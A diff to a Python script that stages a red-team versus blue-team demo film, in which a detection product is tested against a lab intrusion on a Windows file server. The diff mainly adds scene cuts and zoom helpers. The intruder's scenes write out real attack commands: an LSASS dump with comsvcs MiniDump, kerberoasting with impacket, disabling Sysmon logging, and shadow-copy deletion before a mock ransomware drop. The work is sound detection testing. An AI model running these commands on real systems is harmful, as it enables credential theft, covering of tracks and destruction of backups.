@@ -5,9 +5,9 @@ test writes it, the tickets asked for from the attacker's own machine), against 
 RASD on the other side. What RASD expects of every test is written down and sealed before the
 first of them runs (predictions.yml), and opened after the last. Nothing of RASD's own attack kit is used.
 
-The strip under the desktop says what each side is after: red for the intruder, blue for the defender. The intruder
-works from his own console and his own Remote Desktop window; the defender opens the server's screen from his own
-machine ("SOC console"), so no hand types in the other's window.
+The strip under the desktop says what each side is after: red for the intruder, blue for the defender. Each has a desk of
+his own: the intruder's console and his Remote Desktop window stand on one, the defender's terminal, browser and server
+screen ("SOC console") on the other, and neither is ever seen behind the other.
 """
 
 import json
@@ -44,6 +44,11 @@ def red(label, text, status=None):
 
 def wait(s, **more):
     return [{"do": "wait", "s": s, **more}]
+
+
+def desk(side):
+    """Whose desk the scene is at from here on (off camera)."""
+    return [{"do": "side", "side": side, "cut": True}]
 
 
 def hidden(steps):
@@ -140,28 +145,41 @@ def write(name, steps):
     (HERE / f"{name}.json").write_text(json.dumps({"name": name, "steps": steps}, indent=1) + "\n", encoding="utf-8")
 
 
+CONSOLE = ("$k='HKCU:\\Console'; foreach($p in $k,\"$k\\%SystemRoot%_System32_WindowsPowerShell_v1.0_powershell.exe\"){ if(Test-Path $p){ "
+           "sp $p FaceName 'Consolas'; sp $p FontFamily 54; sp $p FontSize 0x160000; sp $p WindowPosition 0x40058 } }; exit")
+
+
+def zoomed(url, first=6):
+    """A page brought to 125%, once: the browser keeps the zoom of each site."""
+    return [{"do": "focus", "win": CHROME, "where": "body"}, {"do": "url", "url": url}, {"do": "wait", "s": first},
+            {"do": "key", "keys": "ctrl+0 ctrl+equal ctrl+equal"}, {"do": "wait", "s": 1}]
+
+
 def s00_prep():
     old = "predictions.seal sealed.at run.yml run.results.json verdict.json alerts.csv health.txt silence.txt scan.txt healthy.jsonl now.jsonl intrusion.jsonl"
     return [
         {"do": "sh", "cmd": CLOSE_RDP + "; " + CLOSE_SOC}, {"do": "wait", "s": 4},
-        {"do": "focus", "win": CHROME, "where": "body"}, {"do": "url", "url": SEARCH}, {"do": "wait", "s": 8},
+        *desk("def"),
+        *zoomed(SEARCH, first=8),
         {"do": "click", "text": "Skip", "timeout": 5, "optional": True},
         {"do": "click", "sel": "[aria-label=\"Close AI assistant popover\"]", "timeout": 5, "optional": True},
+        *zoomed(RULE_PAGE), *zoomed("file:///home/analyst/case/assets.csv", first=3), {"do": "url", "url": SEARCH}, {"do": "wait", "s": 4},
         {"do": "prep", "cmd": "cp /opt/rasd/tools/lab/demo/films/corvane/predictions.yml /opt/rasd/tools/lab/demo/films/corvane/assets.csv ~/case/; rm -rf ~/case/extra; cd ~/case && rm -f " + old
                               + "; rm -f " + INBOX + "/atomic* " + INBOX + "/rasd-shell-*; ssh -o BatchMode=yes kali@192.168.56.128 \"rm -rf ~/op; mkdir -p ~/op\" 2>/dev/null"},
-        # the intruder's console starts in his own folder; the server is made ready from the defender's side, so the first
-        # connection the network sees from the intruder's machine is the intruder's own
-        *clear(KALI), *kali("mkdir -p ~/op && cd ~/op; clear", hold=1),
-        *clear(ANALYST), *open_soc_console(),
+        # the server is made ready from the defender's side, so the first connection the network sees from the intruder's
+        # machine is the intruder's own; its PowerShell is closed and opened again to take the larger type
+        *clear(ANALYST), *open_soc_console(), *soc(["cls", CONSOLE], hold=5), {"do": "rdp_shell", "win": SOC, "fresh": True},
         *soc([ONE_SHELL, "Remove-Item C:\\*.akira, C:\\Temp\\p.cab, $env:USERPROFILE\\Desktop\\akira_readme.txt, $env:TEMP\\Invoke-AtomicTest-ExecutionLog.csv -EA 0",
               "wevtutil sl Microsoft-Windows-Sysmon/Operational /e:true; Start-Service SplunkForwarder; schtasks /Delete /TN spawn /F *> $null; vssadmin create shadow /for=C:; cls"], hold=10),
         {"do": "sh", "cmd": CLOSE_SOC}, {"do": "wait", "s": 4},
         *clear(ANALYST),
+        # the intruder's console starts in his own folder
+        *desk("atk"), *clear(KALI), *kali("mkdir -p ~/op && cd ~/op; clear", hold=1),
     ]
 
 
 def s01_seal():
-    b = clear(ANALYST)
+    b = desk("def")
     b += cue("Before the attack", "The rules as published. From here on, nobody touches them.")
     b += page(RULE_PAGE, scrolls=1, each=4, first=9)
     b += cue("Deceive", "The traps planted in the domain: is each one real, watched and tested?")
@@ -182,9 +200,9 @@ def s01_seal():
 
 
 def s02_entry():
-    b = clear(KALI)
+    b = desk("atk")
     b += red("The way in", "Two stolen passwords: one server's administrator, one employee. First, which door is open?")
-    b += kali("nmap -Pn -n --open -p 88,135,389,445,3389 192.168.56.129 192.168.56.132", hold=7, must="3389/tcp")
+    b += clear(KALI) + kali("nmap -Pn -n --open -p 88,135,389,445,3389 192.168.56.129 192.168.56.132", hold=7, must="3389/tcp")
     b += red("The way in", "No exploit, no malware. He signs in to the file server as its own administrator.")
     b += clear(KALI) + [{"do": "type", "text": SIGN_IN}, {"do": "key", "keys": "Return"}, {"do": "wait", "s": 55}]
     b += [{"do": "rdp_shell"}]
@@ -204,7 +222,7 @@ def by_hand(test):
 
 
 def s03_memory():
-    b = red("The fast way", "He needs an account the domain knows. Windows keeps their secrets in one process: LSASS.")
+    b = desk("atk") + red("The fast way", "He needs an account the domain knows. Windows keeps their secrets in one process: LSASS.")
     b += rdp(["cls", "$p=(Get-Process lsass).Id"], hold=2) + by_hand("T1003.001-2")
     b += rdp(["rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump $p C:\\Windows\\Temp\\lsass.dmp full"], hold=9)
     b += sysmon("comsvcs MiniDump", 120)
@@ -225,8 +243,8 @@ SPNS = ["MSSQLSvc/sqlrpt01.lab.local:1433", "MSSQLSvc/sql01.lab.local:1433",
 
 
 def s04_bait():
-    b = clear(KALI)
-    b += red("The quiet way", "The second password is an employee's. The domain answers him, even from this machine.")
+    b = desk("atk")
+    b += red("The quiet way", "The second password is an employee's. The domain answers him, even from this machine.") + clear(KALI)
     b += kali("impacket-getTGT \"lab.local/n.salem:$(cat ~/.loot/lab)\" -dc-ip 192.168.56.129 2>&1 | tail -2", hold=6, must="Saving ticket")
     b += red("A ticket for every service", "One roastable ticket per service account, each crackable offline at home.")
     b += by_hand("T1558.003-5")
@@ -241,7 +259,7 @@ def s04_bait():
 
 def s05_hold():
     b = red("If they throw him out", "A scheduled task and a run key: two ways back, both looking like nothing.")
-    b = hidden(rdp(["schtasks /Delete /TN spawn /F *> $null; cls"], hold=3)) + b
+    b = desk("atk") + hidden(rdp(["schtasks /Delete /TN spawn /F *> $null; cls"], hold=3)) + b
     b += rdp(["cls"], hold=1) + atomic("T1053.005-2", hold=8) + atomic("T1547.001-1", hold=8)
     b += sysmon("\"/Create /SC ONCE\"")
     b += red("What he came for", "The payroll of the company, packed with a tool Windows ships with.")
@@ -252,7 +270,7 @@ def s05_hold():
 
 
 def s06_dark():
-    b = connect_rdp()
+    b = desk("atk") + connect_rdp()
     b += red("Someone is watching", "Before the blow, he blinds the room. First the sensor's own log.")
     b += rdp(["cls", "wevtutil sl Microsoft-Windows-Sysmon/Operational /e:false",
               "wevtutil gl Microsoft-Windows-Sysmon/Operational | Select-Object -First 3"], hold=5)
@@ -264,7 +282,7 @@ def s06_dark():
 
 
 def s07_blow():
-    b = red("No way back", "First the way home: the copies the company would recover from.")
+    b = desk("atk") + red("No way back", "First the way home: the copies the company would recover from.")
     b += rdp(["cls", "vssadmin list shadows | Select-String 'Copy ID'"], hold=4) + atomic("T1490-1", hold=9)
     b += rdp(["vssadmin list shadows | Select-Object -Last 1"], hold=5)
     b += red("The blow", "One hundred files with the .akira ending, and a letter on the desktop.")
@@ -279,7 +297,7 @@ def s07_blow():
 
 
 def s08_silence():
-    b = cue("The control room", "He blinded the server. He did not know that RASD listens for silence itself.")
+    b = desk("def") + cue("The control room", "He blinded the server. He did not know that RASD listens for silence itself.")
     b += hunt('index=rasd_alerts sourcetype=rasd:health earliest=-30m | rex "host=\\"(?<server>[^\\"]+)" | table _time rasd_health subject server | sort _time', hold=3)
     b += hunt_wait("FS01", hold=9)
     b += cue("The control room", "The watchdog raised it by itself: this server's logs have stopped.", status="ALERT")
@@ -316,7 +334,7 @@ def s08_silence():
 
 
 def s09_thread():
-    b = cue("Pull the thread", "What did the SIEM raise, from the first step until now?")
+    b = desk("def") + cue("Pull the thread", "What did the SIEM raise, from the first step until now?")
     b += hunt("index=rasd_alerts detection=* earliest=-90m | table _time detection | sort _time", hold=3)
     b += hunt_wait("honey_spn", hold=8)
     b += cue("The bait was taken", "One alert nobody can explain away: a ticket for a service nobody runs.", status="ALERT")
@@ -331,7 +349,7 @@ def s09_thread():
 
 
 def s10_open():
-    b = cue("Open the seal", "Same file, same fingerprint. Not one letter changed since before the attack.")
+    b = desk("def") + cue("Open the seal", "Same file, same fingerprint. Not one letter changed since before the attack.")
     b += clear(ANALYST) + analyst("cat sealed.at; sha256sum -c predictions.seal", hold=8, must="predictions.yml: OK")
     b += cue("What really ran", "Atomic Red Team keeps its own log of its tests. The two steps by hand are marked as such.")
     b += soc(["cls", "Compress-Archive $env:TEMP\\Invoke-AtomicTest-ExecutionLog.csv C:\\Temp\\atomic.zip -Force"], hold=4)
@@ -344,14 +362,12 @@ def s10_open():
 
 
 def s11_again():
-    b = hidden([{"do": "sh", "cmd": CLOSE_SOC}, {"do": "wait", "s": 4}]) + connect_rdp()
+    b = hidden([{"do": "sh", "cmd": CLOSE_SOC}, {"do": "wait", "s": 4}]) + desk("atk") + connect_rdp()
     b += hidden(rdp(["1..100 | % { Remove-Item C:\\test.$_.akira -EA 0 }; vssadmin create shadow /for=C:", "cls"], hold=10))
-    b += cue("The second round", "The defender leaves the stolen door open on purpose, and waits behind it.")
-    b += wait(5)
     b += red("He comes back", "He has read the same rules we have. This time he breaks the words themselves.")
     b += rdp([QUOTED], hold=7)
     b += sysmon("vssadmin \"/oldest /quiet\"")
-    b += cue("The command ran", "Windows understood it. The sensor recorded it. The rule was looking for whole words.")
+    b += desk("def") + cue("The command ran", "Windows understood it. The sensor recorded it. The rule was looking for whole words.")
     b += hunt("index=sysmon host=FS01 EventCode=1 Image=*vssadmin.exe earliest=-4m | table _time CommandLine | sort - _time", hold=3)
     b += hunt_wait("/oldest /quiet", hold=8)
     b += cue("Shadow", "The gap Certify named at the start. A second rule for that gap, and only that gap.")
@@ -359,11 +375,11 @@ def s11_again():
     b += clear(ANALYST) + analyst(f"fold -w 170 {SHADOW_SPL} | head -14; echo", hold=8)
     b += cue("Shadow", "It goes into the SIEM as a live alert: created")
     b += clear(ANALYST) + analyst("curl -sk -u admin:$SPLUNK_PASSWORD $SPLUNK_URL/servicesNS/admin/search/saved/searches -d name='RASD Shadow - T1490 quoted recovery words' --data-urlencode search@" + SHADOW_SPL + " -d is_scheduled=1 -d cron_schedule='*/5 * * * *' -d dispatch.earliest_time=-6m -d dispatch.latest_time=now -d alert_type='number of events' -d alert_comparator='greater than' -d alert_threshold=0 -d alert.track=1 -o /dev/null -w '%{http_code}\\n'", hold=6, must="^201\\s*$|\\n201", speed=1.6)
-    b += hidden([{"do": "rdp_shell"}] + rdp(["vssadmin create shadow /for=C:", "cls"], hold=10))
+    b += desk("atk") + hidden([{"do": "rdp_shell"}] + rdp(["vssadmin create shadow /for=C:", "cls"], hold=10))
     b += red("The same trick", "It worked the first time. The same hand types the same words.")
     b += rdp([QUOTED], hold=7)
     b += sysmon("vssadmin \"/oldest /quiet\"", least=2)
-    b += cue("This time", "RASD was waiting for him")
+    b += desk("def") + cue("This time", "RASD was waiting for him")
     b += hunt("| rest /servicesNS/-/-/alerts/fired_alerts/- splunk_server=local | search savedsearch_name=\"RASD Shadow*\" | where trigger_time>relative_time(now(),\"-9m\") | eval fired=strftime(trigger_time,\"%H:%M:%S\") | table savedsearch_name fired", hold=3)
     b += hunt_wait("RASD Shadow - T1490", hold=5)
     b += cue("This time", "RASD was waiting for him", status="ALERT")
@@ -373,7 +389,7 @@ def s11_again():
 
 
 def s12_decide():
-    b = cue("The decision", "All the techniques at once, on this intrusion's logs. What they tell each other:")
+    b = desk("def") + cue("The decision", "All the techniques at once, on this intrusion's logs. What they tell each other:")
     b += clear(ANALYST) + analyst(f"rasd scan intrusion.jsonl {BOTH_LOGS} --assets assets.csv --baseline healthy.jsonl > scan.txt; "
                                   "grep -E '^(shadow|health|evidence|silence|blindpath|deceive|infer) |^  from ' scan.txt", hold=17, timeout=1500, must="from silence")
     b += cue("The decision", "One decision for every detection: deploy, prove first, fix first, or hold")
@@ -394,7 +410,7 @@ CARDS = {
     "s08-silence": ("8", "Silence is not proof", "def", "A quiet screen can mean that all is well, or a hand over the camera."),
     "s09-thread": ("9", "The thread", "def", "Every step leaves something behind. He walks it back to the door."),
     "s10-open": ("10", "The seal is opened", "def", "What was written before the attack, beside what happened."),
-    "s11-again": ("11", "The second round", "both", "The intruder has a better trick. The defender has known about it since the first scene."),
+    "s11-again": ("11", "The second round", "both", "The defender leaves the stolen door open on purpose. The intruder comes back with a better trick."),
     "s12-decide": ("12", "The decision", "def", "Not \"are we protected\". What is proven, and what is still open."),
 }
 
